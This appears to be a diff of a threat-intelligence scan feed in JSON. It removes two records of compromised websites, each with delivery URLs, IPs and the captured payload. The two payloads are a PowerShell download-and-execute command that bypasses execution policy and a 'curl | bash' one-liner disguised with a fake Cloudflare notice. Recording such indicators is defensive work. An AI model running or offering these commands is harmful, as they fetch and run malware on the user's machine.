@@ -7526,45 +7526,5 @@
     ],
     "ReportId": "cmxn4ts8s0fik0omlehensg24",
     "ScannedAt": "2026-12-14T10:30:57.164000+00:00"
-  },
-  {
-    "UrlDomain": "lauramarrone.ar",
-    "DeliveryUrl": [
-      "sentrydb.org",
-      "waluex.com"
-    ],
-    "PayloadUrl": [
-      "https://waluex.com/Ni2oCIN",
-      "https://platform.twitter.com/jot.html"
-    ],
-    "IP": [
-      "144.217.61.179"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/Ni2oCIN';powershell -ep bypass -File $fl\"",
-    "ResolvedDownloadUrl": [
-      "https://waluex.com/Ni2oCIN"
-    ],
-    "ReportId": "cmxmxqlgw06990oml3r0u0bpt",
-    "ScannedAt": "2026-12-14T07:12:30.881000+00:00"
-  },
-  {
-    "UrlDomain": "sureshot.com.au",
-    "DeliveryUrl": [
-      "api-com.cfd"
-    ],
-    "PayloadUrl": [
-      "https://api-com.cfd/c?ray-id=4tq9wro"
-    ],
-    "IP": [
-      "118.139.182.98"
-    ],
-    "Related": [],
-    "Payload": "curl -fsSL \"https://api-com[.]cfd/c?ray-id=4tq9wro\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
-    "ResolvedDownloadUrl": [
-      "https://api-com.cfd/c?ray-id=4tq9wro"
-    ],
-    "ReportId": "cmxmxlo1f05u60oml525yupji",
-    "ScannedAt": "2026-12-14T07:08:40.864000+00:00"
   }
 ]
